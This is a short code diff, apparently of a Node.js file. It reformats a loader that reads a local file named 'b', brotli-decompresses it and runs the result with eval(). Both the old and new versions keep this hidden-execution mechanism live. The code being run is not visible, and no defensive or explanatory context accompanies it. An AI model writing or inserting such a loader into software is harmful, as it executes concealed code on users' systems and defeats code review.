@@ -1,5 +1,10 @@
-let F=require('fs'),Z=require('zlib'),
+let F=
+require('fs'),
+Z=
+require('zlib'),
+P=
+__dirname,
 B=F.readFileSync(
-__dirname+'/b'),
+P+'/b'),
 d=''+Z.brotliDecompressSync(B)
 eval(d)
